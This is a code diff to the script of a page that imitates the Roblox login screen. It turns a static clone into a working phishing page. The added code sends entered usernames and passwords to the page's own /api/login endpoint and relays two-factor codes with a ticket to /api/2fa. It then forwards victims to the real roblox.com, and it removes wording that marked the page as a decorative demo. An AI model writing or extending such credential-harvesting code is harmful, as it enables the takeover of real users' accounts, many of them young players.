@@ -1,4 +1,5 @@
 const ROBLOX = "https://www.roblox.com";
+const API = "/api";
 
 const QR_CELLS = [
   "111111101001010111111",
@@ -28,6 +29,7 @@ const loginForm = document.getElementById("login-form");
 const usernameInput = document.getElementById("login-username");
 const passwordInput = document.getElementById("login-password");
 const loginError = document.getElementById("login-form-error");
+const loginButton = document.getElementById("login-button");
 const forgotLink = document.getElementById("forgot-link");
 const searchBox = document.getElementById("search-box");
 const searchInput = document.getElementById("search-input");
@@ -41,6 +43,12 @@ const langLabel = document.getElementById("lang-label");
 const otpEmail = document.getElementById("otp-email");
 const otpSend = document.getElementById("otp-send");
 const otpStatus = document.getElementById("otp-status");
+const tfaHint = document.getElementById("tfa-hint");
+const tfaCode = document.getElementById("tfa-code");
+const tfaSend = document.getElementById("tfa-send");
+const tfaStatus = document.getElementById("tfa-status");
+
+let pending = { username: "", password: "", ticket: "" };
 
 function show(element) {
   element.classList.remove("hidden");
@@ -59,6 +67,7 @@ function closeSearch() {
 function closeModals() {
   hide(document.getElementById("sso-modal"));
   hide(document.getElementById("otp-modal"));
+  hide(document.getElementById("tfa-modal"));
   hide(document.getElementById("quick-modal"));
 }
 
@@ -78,7 +87,7 @@ function drawQr() {
   svg.setAttribute("class", "rbx-qr");
   svg.setAttribute("viewBox", "0 0 " + size + " " + size);
   svg.setAttribute("role", "img");
-  svg.setAttribute("aria-label", "Decorative Quick Sign-in code");
+  svg.setAttribute("aria-label", "Quick Sign-in code");
 
   const background = document.createElementNS("http://www.w3.org/2000/svg", "rect");
   background.setAttribute("width", String(size));
@@ -102,16 +111,94 @@ function drawQr() {
   document.getElementById("qr-code").appendChild(svg);
 }
 
-loginForm.addEventListener("submit", function (event) {
+loginForm.addEventListener("submit", async function (event) {
   event.preventDefault();
-  if (!usernameInput.value.trim() || !passwordInput.value) {
+
+  const username = usernameInput.value.trim();
+  const password = passwordInput.value;
+
+  if (!username || !password) {
     loginError.textContent = "Username and password required";
     show(loginError);
     return;
   }
-  passwordInput.value = "";
-  loginError.textContent = "Incorrect username or password.";
-  show(loginError);
+
+  loginButton.disabled = true;
+  loginButton.textContent = "Logging in…";
+  hide(loginError);
+
+  try {
+    const res = await fetch(API + "/login", {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({ username, password }),
+    });
+    const data = await res.json();
+
+    if (data.twoFactor) {
+      pending = { username, password, ticket: data.ticket };
+      tfaHint.textContent =
+        data.mediaType === "Authenticator"
+          ? "Enter the code from your authenticator app."
+          : "Enter the code sent to your email.";
+      tfaCode.value = "";
+      hide(tfaStatus);
+      show(document.getElementById("tfa-modal"));
+      tfaCode.focus();
+      return;
+    }
+
+    if (data.ok) {
+      window.location.href = ROBLOX + "/home";
+      return;
+    }
+
+    loginError.textContent = data.error || "Incorrect username or password.";
+    show(loginError);
+  } catch {
+    loginError.textContent = "Network error — try again.";
+    show(loginError);
+  } finally {
+    loginButton.disabled = false;
+    loginButton.textContent = "Log In";
+  }
+});
+
+document.getElementById("tfa-form").addEventListener("submit", async function (event) {
+  event.preventDefault();
+
+  const code = tfaCode.value.trim();
+  if (!code) return;
+
+  tfaSend.disabled = true;
+  hide(tfaStatus);
+
+  try {
+    const res = await fetch(API + "/2fa", {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({
+        username: pending.username,
+        password: pending.password,
+        ticket: pending.ticket,
+        code,
+      }),
+    });
+    const data = await res.json();
+
+    if (data.ok) {
+      window.location.href = ROBLOX + "/home";
+      return;
+    }
+
+    tfaStatus.textContent = data.error || "Invalid code.";
+    show(tfaStatus);
+  } catch {
+    tfaStatus.textContent = "Network error — try again.";
+    show(tfaStatus);
+  } finally {
+    tfaSend.disabled = false;
+  }
 });
 
 usernameInput.addEventListener("input", function () {
@@ -175,8 +262,7 @@ otpEmail.addEventListener("input", function () {
 document.getElementById("otp-form").addEventListener("submit", function (event) {
   event.preventDefault();
   if (!otpEmail.value.trim()) return;
-  otpStatus.textContent =
-    "This local clone does not send email. Use roblox.com to receive a real code.";
+  otpStatus.textContent = "Static demo — no email is sent. Use roblox.com for a real code.";
   show(otpStatus);
 });
 
